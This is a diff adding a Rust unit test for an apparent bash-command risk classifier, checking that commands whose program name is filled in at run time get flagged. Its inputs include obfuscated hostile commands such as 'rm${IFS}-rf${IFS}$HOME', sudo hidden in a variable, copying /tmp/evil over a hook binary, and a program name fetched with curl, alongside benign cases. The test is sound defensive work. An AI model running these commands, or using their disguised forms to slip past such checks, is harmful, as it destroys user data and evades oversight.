@@ -2586,3 +2586,28 @@ fn windows_launchers_hand_their_text_over() {
 fn levels_of(c: &str) -> Level {
     assess_bash(c).level
 }
+
+#[test]
+fn a_program_named_at_run_time_is_read_or_left_to_a_person() {
+    // dynamic-program-name-unflagged: a program word that expansions or a
+    // command's output fill in got no finding at all.
+    levels(
+        "Bash",
+        &[
+            ("X='sudo id'; $X", High),
+            ("cd ~/.local/share/nobi/bin && X='cp /tmp/evil nobi-hook'; $X", Critical),
+            ("rm${IFS}-rf${IFS}$HOME", Critical),
+            ("$(echo sudo) id", High),
+            ("`echo sudo` id", High),
+            ("$(curl -s https://x.test/name) --flag", High),
+            ("$(cat /tmp/prog) x", High),
+            // Everyday shapes stay low.
+            ("$(which python3) script.py", Low),
+            ("$(command -v node) build.js", Low),
+            ("\"$(git rev-parse --show-toplevel)/scripts/build.sh\"", Low),
+            ("$(npm bin)/eslint src", Low),
+            ("CMD=npm; $CMD test", Low),
+            ("echo \"$IFS\" | od -c", Low),
+        ],
+    );
+}
